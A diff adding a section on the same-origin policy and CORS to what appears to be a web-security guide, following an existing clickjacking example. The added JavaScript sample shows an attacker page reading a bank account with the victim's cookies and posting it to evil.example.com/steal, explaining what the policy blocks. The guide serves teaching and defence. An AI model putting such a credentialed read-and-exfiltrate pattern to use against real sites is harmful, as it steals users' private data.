@@ -824,3 +824,32 @@ The attacker might place a sensitive page underneath a fake button:
 ```
 
 If the victim is signed in to bank.example.com, the framed page loads with their bank session. The attacker doesn't need to read the page, they just need to bait the victim into clicking on the fake button and triggering the real page's action.
+
+### Same-Origin and Referrer Policies
+
+The same-origin policy stops client-side JavaScript from reading data from another origin unless that origin explicitly allows it.
+
+An origin combines scheme (https), host (api.example.com), and port (443), so changing any one of them changes the origin.
+
+#### Cross-Origin Reads
+
+Imagine a user is logged into https://bank.example.com, then visits an attacker-controlled sibling origin at https://evil.example.com. Without the same-origin policy, the attacker's page could do this:
+
+```js
+// make a request for account details using the user's
+// signed-in session cookie
+const response = await fetch("https://bank.example.com/account", {
+  credentials: "include",
+});
+const account = await response.json();
+
+// send the sensitive data back to the attacker's server
+await fetch("https://evil.example.com/steal", {
+  method: "POST",
+  body: JSON.stringify(account),
+});
+```
+
+### Cross-Origin Resource Sharing
+
+Cross-Origin Resource Sharing (CORS) lets a server tell browsers which other origins may read its responses. It's a browser security mechanism, not authentication, and it doesn't stop requests from curl, server-side programs, or other non-browser clients.
